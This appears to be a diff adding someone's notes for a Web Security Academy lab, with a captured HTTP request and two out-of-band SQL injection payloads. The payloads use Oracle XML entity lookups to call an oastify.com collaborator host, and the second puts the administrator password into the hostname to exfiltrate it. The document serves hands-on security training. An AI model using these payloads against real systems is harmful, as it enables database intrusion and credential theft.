@@ -1,0 +1,29 @@
+org req :-
+
+
+GET /filter?category=Gifts HTTP/2
+Host: 0a4b00de03fe8abe8080082200d600fd.web-security-academy.net
+Cookie: TrackingId=M7xV8qrNFan7Nexg; session=qXywhnLOdqssjYPXarhoPCbIVjshrFru
+Sec-Ch-Ua: "Not-A.Brand";v="24", "Chromium";v="146"
+Sec-Ch-Ua-Mobile: ?0
+Sec-Ch-Ua-Platform: "Windows"
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Referer: https://0a4b00de03fe8abe8080082200d600fd.web-security-academy.net/
+Accept-Encoding: gzip, deflate, br
+Priority: u=0, i
+
+
+
+steps :-
+
+'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//c6jqq2qw4xbqsiwz5xcqahelpcv3jv7k.oastify.com/">+%25remote%3b]>'),'/l')+FROM+dual--
+
+
+'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'c6jqq2qw4xbqsiwz5xcqahelpcv3jv7k.oastify.com/">+%25remote%3b]>'),'/l')+FROM+dual--
